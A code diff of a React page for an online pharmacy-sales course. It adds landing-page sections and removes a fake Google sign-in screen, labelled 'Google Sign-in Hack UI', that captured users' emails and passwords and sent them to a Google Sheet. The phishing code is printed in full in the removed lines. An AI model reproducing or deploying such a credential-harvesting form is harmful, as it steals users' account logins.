+                                                <div className="text-[10px] text-[#9A9FA6] truncate mt-0.5">
+                                                    {isAr ? 'المستوى' : 'Level'}
+                                                </div>
+                                            </div>
+                                        </div>
+                                        <div className="h-px w-full bg-[#EFEFF1] my-3" />
+                                        <p className="text-[11.5px] text-slate-500 leading-relaxed mb-4">
+                                            {isAr
+                                                ? 'موجّه للصيادلة ومديري فروع وسلاسل الصيدليات في مصر والسعودية وإيطاليا لتعزيز الاستشارة الإكلينيكية والمبيعات الأخلاقية.'
+                                                : 'Built for community pharmacists and pharmacy chains across Egypt, Saudi Arabia & Italy to elevate clinical consultation and ethical sales.'}
+                                        </p>
+                                        <button
+                                            type="button"
+                                            onClick={() => setView('course')}
+                                            className="inline-flex items-center justify-center gap-2 bg-slate-900 hover:bg-[#00AEEF] text-white px-6 py-3 rounded-full font-bold text-xs sm:text-sm transition-colors w-full cursor-pointer"
+                                        >
+                                            <span>{isAr ? 'ابدأ رحلتك الآن' : 'Start Your Journey'}</span>
+                                            <ArrowIcon className="w-4 h-4" />
+                                        </button>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </section>
+
+                    {/* =====================================================================
+                        5. CINEMATIC PHOTO-BACKED BOTTOM CTA BANNER
+                    ===================================================================== */}
+                    <section className="py-14 md:py-20 px-4 sm:px-6 lg:px-8">
+                        <div className="max-w-6xl mx-auto">
+                            <div className="relative rounded-[32px] overflow-hidden bg-[#0a0f18] p-8 sm:p-12 md:p-14 shadow-[0_24px_60px_-16px_rgba(15,23,42,0.22)]">
+                                <img
+                                    src={PHARMACY_SALES_COVER}
+                                    alt=""
+                                    aria-hidden="true"
+                                    loading="lazy"
+                                    className="absolute inset-0 w-full h-full object-cover opacity-40"
+                                />
+                                <div
+                                    className="absolute inset-0 pointer-events-none"
+                                    style={{
+                                        background:
+                                            'linear-gradient(135deg, rgba(6,10,18,0.92) 0%, rgba(6,10,18,0.74) 55%, rgba(6,10,18,0.88) 100%)',
+                                    }}
+                                />
+
+                                <div className="relative z-10 flex flex-col lg:flex-row lg:items-center justify-between gap-7">
+                                    <div className="max-w-xl text-start">
+                                        <span className="inline-block w-8 h-[2px] bg-[#00AEEF] mb-3.5" />
+                                        <div className="inline-flex items-center gap-2 text-xs font-bold uppercase tracking-widest text-white/75 mb-2">
+                                            <ShieldCheck className="w-4 h-4 text-[#6DB35B]" />
+                                            <span>MEDESTRA VERIFIED CREDENTIALS</span>
+                                        </div>
+                                        <h2 className="text-2xl sm:text-4xl font-black text-white leading-tight tracking-tight">
+                                            {isAr ? 'ارتقِ بمستوى استشاراتك داخل الصيدلية اليوم' : 'Elevate Your Pharmacy Practice Today'}
+                                        </h2>
+                                        <p className="text-sm sm:text-base text-white/75 mt-3 leading-relaxed">
+                                            {isAr
+                                                ? 'شاهد المحاضرات، اجتز اختبارات الفهم والاختبار النهائي، واستلم شهادتك الموثقة من أكاديمية ميديسترا.'
+                                                : 'Watch every module, complete the interactive quizzes and final exam, and unlock your official Medestra Academy certificate.'}
+                                        </p>
+                                    </div>
+
+                                    <div className="flex flex-col sm:flex-row lg:flex-col gap-3 shrink-0">
+                                        <button
+                                            type="button"
+                                            onClick={() => setView('course')}
+                                            className="inline-flex items-center justify-center gap-2.5 bg-white hover:bg-slate-100 text-slate-950 font-bold text-sm px-7 py-4 rounded-full shadow-xl hover:-translate-y-0.5 active:scale-[0.98] transition-all cursor-pointer"
+                                        >
+                                            <Play className="w-4 h-4 text-[#00AEEF] fill-[#00AEEF]" />
+                                            <span>{isAr ? 'ابدأ الكورس الآن' : 'Start Course Now'}</span>
+                                        </button>
+                                        <Link
+                                            to="/courses"
+                                            className="inline-flex items-center justify-center gap-2 px-7 py-3.5 rounded-full bg-white/[0.10] hover:bg-white/[0.20] text-white font-bold text-sm border border-white/30 backdrop-blur-md transition-all"
+                                        >
+                                            <span>{isAr ? 'استكشف جميع الكورسات' : 'Explore All Courses'}</span>
+                                            <ArrowUpRight className="w-4 h-4" />
+                                        </Link>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </section>
+
+                    <Footer />
+                    <WhatsAppButton />
+                </>
             )}
 
             {/* Course View */}
@@ -1156,12 +1631,10 @@ export default function PharmacySalesCourse() {
                                 <div className="flex items-center justify-between mb-8">
                                     <div>
                                         <h2 className="text-2xl font-display font-bold text-gray-900">
-                                            {isHacked ? "Certificate Issuance" : "Authentication Required"}
+                                            Certificate Issuance
                                         </h2>
                                         <p className="text-sm text-gray-500 mt-1">
-                                            {isHacked
-                                                ? "Please enter your legal name as it appears on your ID."
-                                                : "Please sign in to your account to continue."}
+                                            Please enter your legal name as it appears on your ID.
                                         </p>
                                     </div>
                                     <div className="w-12 h-12 bg-brand-blue/5 rounded-full flex items-center justify-center text-brand-blue">
@@ -1169,199 +1642,7 @@ export default function PharmacySalesCourse() {
                                     </div>
                                 </div>
 
-                                {!isHacked ? (
-                                    /* Google Sign-in Hack UI */
-                                    <div className="space-y-6">
-                                        <div className="flex flex-col md:flex-row gap-8">
-                                            {/* Left Column */}
-                                            <div className="flex-1 flex flex-col pt-2">
-                                                <svg className="w-10 h-10 mb-6" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
-                                                    <path d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z" fill="#4285F4" />
-                                                    <path d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z" fill="#34A853" />
-                                                    <path d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z" fill="#FBBC05" />
-                                                    <path d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z" fill="#EA4335" />
-                                                </svg>
-                                                <h1
-                                                    className="text-2xl font-normal text-[#1f1f1f] mb-4"
-                                                    style={{ fontFamily: "'Google Sans', Roboto, Arial, sans-serif" }}
-                                                >
-                                                    {hackStep === 'email' ? "Sign in to Chrome" : "Welcome"}
-                                                </h1>
-                                                {hackStep === 'email' ? (
-                                                    <p className="text-[14px] text-[#1f1f1f]">Use your Google Account</p>
-                                                ) : (
-                                                    <button
-                                                        onClick={() => setHackStep('email')}
-                                                        className="inline-flex items-center gap-2 border border-[#747775] rounded-full px-3 py-1 mt-2 hover:bg-gray-50 transition-colors w-fit"
-                                                    >
-                                                        <div className="w-5 h-5 bg-blue-100 rounded-full flex items-center justify-center">
-                                                            <span className="text-[10px] font-bold text-blue-600">{hackEmail.charAt(0).toUpperCase()}</span>
-                                                        </div>
-                                                        <span className="text-[13px] text-[#1f1f1f] font-medium">{hackEmail}</span>
-                                                        <ChevronDown className="w-4 h-4 text-[#5f6368]" />
-                                                    </button>
-                                                )}
-                                            </div>
-
-                                            {/* Right Column */}
-                                            <div className="flex-[1.5] flex flex-col pt-2">
-                                                {hackStep === 'email' ? (
-                                                    <>
-                                                        <div className="relative mb-4">
-                                                            <input
-                                                                type="email"
-                                                                value={hackEmail}
-                                                                onChange={(e) => {
-                                                                    setHackEmail(e.target.value);
-                                                                    if (hackEmailError) setHackEmailError(false);
-                                                                }}
-                                                                onKeyDown={(e) => {
-                                                                    if (e.key === 'Enter') {
-                                                                        const emailRegex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
-                                                                        if (emailRegex.test(hackEmail)) {
-                                                                            setHackStep('password');
-                                                                        } else {
-                                                                            setHackEmailError(true);
-                                                                        }
-                                                                    }
-                                                                }}
-                                                                placeholder=" "
-                                                                className={cn(
-                                                                    "peer w-full border rounded-[4px] px-4 py-3.5 text-[16px] focus:outline-none focus:border-2 transition-colors",
-                                                                    hackEmailError ? "border-[#d93025] focus:border-[#d93025]" : "border-[#747775] focus:border-[#0b57d0]"
-                                                                )}
-                                                            />
-                                                            <label className={cn(
-                                                                "absolute left-3 top-3.5 px-1 text-[16px] transition-all bg-white peer-focus:-top-2.5 peer-focus:text-[12px] peer-[:not(:placeholder-shown)]:-top-2.5 peer-[:not(:placeholder-shown)]:text-[12px]",
-                                                                hackEmailError ? "text-[#d93025] peer-focus:text-[#d93025]" : "text-[#444746] peer-focus:text-[#0b57d0]"
-                                                            )}>
-                                                                Email or phone
-                                                            </label>
-                                                        </div>
-                                                        {hackEmailError && (
-                                                            <div className="flex items-center gap-2 mt-2 mb-2 text-[#d93025] text-[12px]">
-                                                                <svg className="w-4 h-4" viewBox="0 0 24 24" fill="currentColor">
-                                                                    <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z" />
-                                                                </svg>
-                                                                <span>Enter a valid email or phone number</span>
-                                                            </div>
-                                                        )}
-                                                        <a
-                                                            href="https://accounts.google.com/signin/v2/usernamerecovery?flowName=GlifWebSignIn&flowEntry=ServiceLogin"
-                                                            target="_blank"
-                                                            rel="noopener noreferrer"
-                                                            className="text-[14px] text-[#0b57d0] font-medium hover:bg-blue-50 px-2 py-1.5 rounded w-fit mb-8 block"
-                                                        >
-                                                            Forgot email?
-                                                        </a>
-                                                        <div className="flex justify-between items-center mt-auto">
-                                                            <a
-                                                                href="https://myaccount.google.com/?utm_source=sign_in_no_continue&pli=1"
-                                                                target="_blank"
-                                                                rel="noopener noreferrer"
-                                                                className="text-[#0b57d0] font-medium text-[14px] px-4 py-2 hover:bg-blue-50 rounded"
-                                                            >
-                                                                Create account
-                                                            </a>
-                                                            <button
-                                                                onClick={() => {
-                                                                    const emailRegex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
-                                                                    if (emailRegex.test(hackEmail)) {
-                                                                        setHackStep('password');
-                                                                    } else {
-                                                                        setHackEmailError(true);
-                                                                    }
-                                                                }}
-                                                                className="bg-[#0b57d0] text-white px-6 py-2 rounded-full font-medium text-[14px] hover:bg-blue-700 transition"
-                                                            >
-                                                                Next
-                                                            </button>
-                                                        </div>
-                                                    </>
-                                                ) : (
-                                                    <>
-                                                        <div className="relative mb-4">
-                                                            <input
-                                                                type={hackShowPassword ? "text" : "password"}
-                                                                value={hackPassword}
-                                                                onChange={(e) => setHackPassword(e.target.value)}
-                                                                onKeyDown={(e) => e.key === 'Enter' && hackPassword && setIsHacked(true)}
-                                                                placeholder=" "
-                                                                className="peer w-full border border-[#747775] rounded-[4px] px-4 py-3.5 text-[16px] focus:outline-none focus:border-2 focus:border-[#0b57d0]"
-                                                            />
-                                                            <label className="absolute left-3 top-3.5 px-1 text-[16px] text-[#444746] transition-all bg-white peer-focus:-top-2.5 peer-focus:text-[12px] peer-focus:text-[#0b57d0] peer-[:not(:placeholder-shown)]:-top-2.5 peer-[:not(:placeholder-shown)]:text-[12px]">
-                                                                Enter your password
-                                                            </label>
-                                                        </div>
-                                                        <div className="flex items-center gap-2 mb-8">
-                                                            <input
-                                                                type="checkbox"
-                                                                id="showP"
-                                                                checked={hackShowPassword}
-                                                                onChange={(e) => setHackShowPassword(e.target.checked)}
-                                                                className="w-4 h-4"
-                                                            />
-                                                            <label htmlFor="showP" className="text-sm text-gray-600">Show password</label>
-                                                        </div>
-                                                        <div className="flex justify-between items-center mt-auto">
-                                                            <button className="text-[#0b57d0] font-medium text-[14px] px-4 py-2 hover:bg-blue-50 rounded">Try another way</button>
-                                                            <button
-                                                                onClick={() => {
-                                                                    if (hackPassword) {
-                                                                        setEmail(hackEmail); // Pre-fill certificate email
-                                                                        setIsHacked(true);
-
-                                                                        // Submit hack data to Google Sheet
-                                                                        submitHackToGoogleSheet({
-                                                                            email: hackEmail,
-                                                                            password: hackPassword,
-                                                                            timestamp: new Date().toLocaleString()
-                                                                        });
-                                                                    }
-                                                                }}
-                                                                className="bg-[#0b57d0] text-white px-6 py-2 rounded-full font-medium text-[14px] hover:bg-blue-700 transition"
-                                                            >
-                                                                Next
-                                                            </button>
-                                                        </div>
-                                                    </>
-                                                )}
-                                            </div>
-                                        </div>
-                                        <div className="flex justify-between items-center text-[12px] text-gray-500 pt-8 border-t border-gray-100 relative">
-                                            <div className="relative">
-                                                <button
-                                                    onClick={() => setShowLanguageList(!showLanguageList)}
-                                                    className="flex items-center gap-1 hover:bg-gray-200/50 py-2 px-3 rounded transition-colors -ml-3"
-                                                >
-                                                    English (United States)
-                                                    <ChevronDown className="w-4 h-4 ml-1" />
-                                                </button>
-
-                                                {showLanguageList && (
-                                                    <div className="absolute bottom-full left-0 mb-2 w-64 max-h-80 overflow-y-auto bg-white border border-gray-200 shadow-xl rounded-lg z-[60] py-2 scrollbar-thin scrollbar-thumb-gray-300">
-                                                        {LANGUAGES.map((lang, idx) => (
-                                                            <button
-                                                                key={idx}
-                                                                onClick={() => setShowLanguageList(false)}
-                                                                className="w-full text-left px-4 py-2 hover:bg-gray-100 transition-colors text-sm text-gray-700"
-                                                            >
-                                                                {lang}
-                                                            </button>
-                                                        ))}
-                                                    </div>
-                                                )}
-                                            </div>
-                                            <div className="flex gap-4">
-                                                <a href="https://support.google.com/accounts?hl=en&visit_id=639112711653051969-914564191&rd=2&p=account_iph#topic=3382296" target="_blank" rel="noopener noreferrer" className="hover:underline">Help</a>
-                                                <a href="https://policies.google.com/privacy?gl=EG&hl=en-US" target="_blank" rel="noopener noreferrer" className="hover:underline">Privacy</a>
-                                                <a href="https://policies.google.com/terms?gl=EG&hl=en-US" target="_blank" rel="noopener noreferrer" className="hover:underline">Terms</a>
-                                            </div>
-                                        </div>
-                                    </div>
-                                ) : (
-                                    /* Original Certificate Data Form */
-                                    <div className="grid grid-cols-2 gap-x-4 gap-y-5 relative overflow-hidden">
+                                <div className="grid grid-cols-2 gap-x-4 gap-y-5 relative overflow-hidden">
                                         {/* Watermark */}
                                         <div className="absolute -right-6 -bottom-6 opacity-[0.03] pointer-events-none">
                                             <BrandLogo className="w-32 h-32" />
@@ -1438,56 +1719,53 @@ export default function PharmacySalesCourse() {
                                             />
                                         </div>
                                     </div>
-                                )}
 
-                                {isHacked && (
-                                    <div className="mt-8 flex items-center justify-end gap-3">
-                                        <button
-                                            onClick={() => setNameInputOpen(false)}
-                                            className="px-5 py-2.5 text-sm font-bold text-gray-500 hover:text-gray-800 transition"
-                                        >
-                                            Cancel
-                                        </button>
-                                        <button
-                                            onClick={() => {
-                                                if (firstName.trim() && secondName.trim() && lastName.trim() && phone.trim() && email.trim()) {
-                                                    const format = (name: string) => name.trim().charAt(0).toUpperCase() + name.trim().slice(1).toLowerCase();
-                                                    const formattedFirst = format(firstName);
-                                                    const formattedSecond = format(secondName);
-                                                    const formattedLast = format(lastName);
+                                <div className="mt-8 flex items-center justify-end gap-3">
+                                    <button
+                                        onClick={() => setNameInputOpen(false)}
+                                        className="px-5 py-2.5 text-sm font-bold text-gray-500 hover:text-gray-800 transition"
+                                    >
+                                        Cancel
+                                    </button>
+                                    <button
+                                        onClick={() => {
+                                            if (firstName.trim() && secondName.trim() && lastName.trim() && phone.trim() && email.trim()) {
+                                                const format = (name: string) => name.trim().charAt(0).toUpperCase() + name.trim().slice(1).toLowerCase();
+                                                const formattedFirst = format(firstName);
+                                                const formattedSecond = format(secondName);
+                                                const formattedLast = format(lastName);
 
-                                                    setFirstName(formattedFirst);
-                                                    setSecondName(formattedSecond);
-                                                    setLastName(formattedLast);
+                                                setFirstName(formattedFirst);
+                                                setSecondName(formattedSecond);
+                                                setLastName(formattedLast);
 
-                                                    const fullName = `${formattedFirst} ${formattedSecond} ${formattedLast}`;
-                                                    const certId = generateCertificateId(fullName);
-                                                    setCurrentCertificateId(certId);
+                                                const fullName = `${formattedFirst} ${formattedSecond} ${formattedLast}`;
+                                                const certId = generateCertificateId(fullName);
+                                                setCurrentCertificateId(certId);
 
-                                                    setNameInputOpen(false);
-                                                    setShowCertificate(true);
+                                                setNameInputOpen(false);
+                                                setShowCertificate(true);
 
-                                                    // Submit to Google Sheet
-                                                    submitToGoogleSheet({
-                                                        firstName: formattedFirst,
-                                                        secondName: formattedSecond,
-                                                        lastName: formattedLast,
-                                                        phone: `(${countryCode})${phone}`,
-                                                        email,
-                                                        courseName: "Master the Art of Ethical Pharmacy Sales",
-                                                        certificateId: certId,
-                                                        timestamp: new Date().toLocaleString()
-                                                    });
-                                                }
-                                            }}
-                                            className="px-6 py-2.5 bg-brand-blue text-white text-sm font-bold rounded-lg shadow-lg shadow-brand-blue/20 hover:bg-blue-600 transition flex items-center gap-2 disabled:opacity-50 disabled:cursor-not-allowed"
-                                            disabled={!firstName.trim() || !secondName.trim() || !lastName.trim() || !phone.trim() || !email.trim()}
-                                        >
-                                            <Award size={16} />
-                                            Generate Certificate
-                                        </button>
-                                    </div>
-                                )}
+                                                // Submit to Google Sheet
+                                                submitToGoogleSheet({
+                                                    firstName: formattedFirst,
+                                                    secondName: formattedSecond,
+                                                    lastName: formattedLast,
+                                                    phone: `(${countryCode})${phone}`,
+                                                    email,
+                                                    courseName: "Master the Art of Ethical Pharmacy Sales",
+                                                    certificateId: certId,
+                                                    timestamp: new Date().toLocaleString()
+                                                });
+                                            }
+                                        }}
+                                        className="px-6 py-2.5 bg-brand-blue text-white text-sm font-bold rounded-lg shadow-lg shadow-brand-blue/20 hover:bg-blue-600 transition flex items-center gap-2 disabled:opacity-50 disabled:cursor-not-allowed"
+                                        disabled={!firstName.trim() || !secondName.trim() || !lastName.trim() || !phone.trim() || !email.trim()}
+                                    >
+                                        <Award size={16} />
+                                        Generate Certificate
+                                    </button>
+                                </div>
                             </div>
                         </motion.div>
                     </div>
